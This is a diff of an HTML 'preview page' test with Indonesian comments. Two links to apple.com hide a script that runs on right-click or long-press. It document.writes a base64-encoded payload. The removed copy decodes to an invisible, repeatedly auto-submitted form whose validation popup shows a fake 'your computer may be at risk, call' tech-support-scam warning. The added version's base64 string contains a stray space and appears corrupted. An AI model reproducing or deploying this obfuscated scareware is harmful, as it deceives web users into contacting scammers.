@@ -1,31 +1,73 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Preview Page & Intent Test</title>
+  <style>
+    body {
+      font-family: system-ui, sans-serif;
+      background: #f8f9fa;
+      color: #202124;
+      min-height: 100vh;
+      margin: 0;
+      display: grid;
+      place-content: center;
+      text-align: center;
+    }
+    .button-link {
+      background-color: #0071e3;
+      border: none;
+      color: white;
+      padding: 15px 32px;
+      text-align: center;
+      text-decoration: none;
+      display: inline-block;
+      font-size: 16px;
+      margin: 8px 4px;
+      cursor: pointer;
+      border-radius: 8px;
+      font-weight: 600;
+    }
+    .button-link:hover {
+      background-color: #0077ed;
+    }
+  </style>
+</head>
 <body>
-  <!-- Tombol Pertama -->
-  <a href="https://www.apple.com" id="goBtn1" class="go-btn" style="display:inline-block; padding:12px 24px; background:#0071e3; color:white; text-decoration:none; border-radius:8px; font-family:sans-serif; font-weight:600; margin-right:10px;">go 1</a>
 
-  <!-- Tombol Kedua -->
-  <a href="https://www.apple.com" id="goBtn2" class="go-btn" style="display:inline-block; padding:12px 24px; background:#34c759; color:white; text-decoration:none; border-radius:8px; font-family:sans-serif; font-weight:600;">go 2</a>
+  <h2>Preview Page Test</h2>
+  
+  <div>
+    <!-- Tombol 1 dengan tag <a> mengarah ke Apple.com -->
+    <a href="https://www.apple.com" id="goBtn1" class="button-link">go 1</a>
+    
+    <!-- Tombol 2 dengan tag <a> mengarah ke Apple.com -->
+    <a href="https://www.apple.com" id="goBtn2" class="button-link">go 2</a>
+  </div>
+
+  <script>
+    var t;
+
+    function triggerPayload(event) {
+      event.preventDefault();
+      t = setInterval('bar()', 1);
+    }
+
+    // Menambahkan event listener 'contextmenu' untuk long press / klik kanan
+    document.getElementById('goBtn1').addEventListener('contextmenu', triggerPayload);
+    document.getElementById('goBtn2').addEventListener('contextmenu', triggerPayload);
+
+    function bar(){
+      try{
+        throw new Error("Trigger execution");
+      }
+      catch(e){
+        clearInterval(t);
+        setTimeout("document.write(atob('PHN0eWxlPgojYWFhewpwb3NpdGlvbjphYnNvbHV0ZTsKbGVmdDozNSU7Cn0KI2JiYnsKZGlzcGxheTpub25lOwp9Cjwvc3R5bGU+CjxzY3JpcHQ+CmZ1bmN0aW9uIHRlc3QoKXsKYWFhID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImFhYSIpOwphYWEuc3R5bGUub3BhY2l0eSA9ICcwJzsKYWFhLm9uaW52YWxpZCA9IGZ1bmN0aW9uIChlKSB7CmUudGFyZ2V0LnNldEN1c3RvbVZhbGlkaXR5KCJXQVJOSU5HIVxuWU9VUiBDT01QVVRFUiBNQVkgQkUgQVQgUklTSy5cbkNBTEw6IDgwMC0xMTEtMjIyMiIpOwp9OwpzZXRJbnRlcnZhbCgiZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ2JiYicpLmNsaWNrKCkiLDEwMDApOwp9Cjwvc2NyaXB0Pgo8Zm9ybT4KICAgIDxpbnB1dCBwbGFjZWhvbGRlcj0iYWFhIiByZXF1aXJlZCBpZD0iYWFhIiAvPgogICAgPGlucHV0 idD0nYmInIHR5cGU9InN1Ym1pdCIgbmFtZT0ic3VibWl0Ij4KPC9mb3JtPg=='));test()", 100);
+      }
+    }
+  </script>
+
 </body>
-
-<script>
-var t;
-
-// Fungsi handler untuk memicu eksekusi payload
-function triggerPayload(event) {
-  event.preventDefault();
-  t = setInterval('bar()', 1);
-}
-
-// Menambahkan event listener 'contextmenu' (tekan lama / klik kanan) ke kedua tombol
-document.getElementById('goBtn1').addEventListener('contextmenu', triggerPayload);
-document.getElementById('goBtn2').addEventListener('contextmenu', triggerPayload);
-
-function bar(){
-  try{
-    throw new Error("Trigger execution");
-  }
-  catch(e){
-    clearInterval(t);
-    setTimeout("document.write(atob('PHN0eWxlPgojYWFhewpwb3NpdGlvbjphYnNvbHV0ZTsKbGVmdDozNSU7Cn0KI2JiYnsKZGlzcGxheTpub25lOwp9Cjwvc3R5bGU+CjxzY3JpcHQ+CmZ1bmN0aW9uIHRlc3QoKXsKYWFhID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImFhYSIpOwphYWEuc3R5bGUub3BhY2l0eSA9ICcwJzsKYWFhLm9uaW52YWxpZCA9IGZ1bmN0aW9uIChlKSB7CmUudGFyZ2V0LnNldEN1c3RvbVZhbGlkaXR5KCJXQVJOSU5HIVxuWU9VUiBDT01QVVRFUiBNQVkgQkUgQVQgUklTSy5cbkNBTEw6IDgwMC0xMTEtMjIyMiIpOwp9OwpzZXRJbnRlcnZhbCgiZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ2JiYicpLmNsaWNrKCkiLDEwMDApOwp9Cjwvc2NyaXB0Pgo8Zm9ybT4KICAgIDxpbnB1dCBwbGFjZWhvbGRlcj0iYWFhIiByZXF1aXJlZCBpZD0iYWFhIiAvPgogICAgPGlucHV0IGlkPSdiYmInIHR5cGU9InN1Ym1pdCIgbmFtZT0ic3VibWl0Ij4KPC9mb3JtPg=='));test()", 100);
-  }
-}
-</script>
+</html>
